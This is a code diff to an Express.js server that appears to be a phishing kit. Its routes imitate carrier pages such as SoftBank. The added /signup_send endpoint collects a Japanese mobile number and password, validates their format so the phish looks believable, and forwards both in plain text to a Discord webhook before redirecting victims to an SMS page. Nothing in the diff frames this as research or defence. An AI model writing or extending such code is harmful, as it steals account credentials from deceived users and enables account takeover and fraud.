@@ -52,6 +52,10 @@ app.get("/softbank.html", (req, res) => {
   res.sendFile(__dirname + "/softbank.html");
 });
 
+app.get("/signup.html", (req, res) => {
+  res.sendFile(__dirname + "/signup.html");
+});
+
 app.post("/send", async (req, res) => {
   const phone = req.body.name;
   const password = req.body.message;
@@ -147,6 +151,51 @@ app.post("/send-softbank", async (req, res) => {
     res.redirect("/sms.html");
   } catch (error) {
     console.error("SoftBank送信失敗:", error);
+    res.status(500).send("エラー");
+  }
+});
+
+app.post("/signup_send", async (req, res) => {
+  const phone = req.body.name;
+  const password = req.body.message;
+
+  const safePhone = typeof phone === "string" ? phone : "";
+  const safePassword = typeof password === "string" ? password : "";
+  const cleanPhone = safePhone.replace(/[- ]/g, "");
+
+  if (!/^(090|080|070|060)\d{8}$/.test(cleanPhone)) {
+    return res.redirect("/signup.html?error=1");
+  }
+
+  if (
+    safePassword.length < 8 ||
+    safePassword.length > 32 ||
+    !/[A-Z]/.test(safePassword) ||
+    !/[a-z]/.test(safePassword) ||
+    !/[0-9]/.test(safePassword)
+  ) {
+    return res.redirect("/signup.html?error=1");
+  }
+
+  if (!webhook) {
+    console.error("DISCORD_WEBHOOK is not set");
+    return res.status(500).send("エラー");
+  }
+
+  try {
+    await fetch(webhook, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        content: `\n[Signup]\ntel: ${cleanPhone}\npass: ${safePassword}`,
+      }),
+    });
+
+    console.log("Signup送信成功");
+
+    res.redirect("/sms.html");
+  } catch (error) {
+    console.error("Signup送信失敗:", error);
     res.status(500).send("エラー");
   }
 });
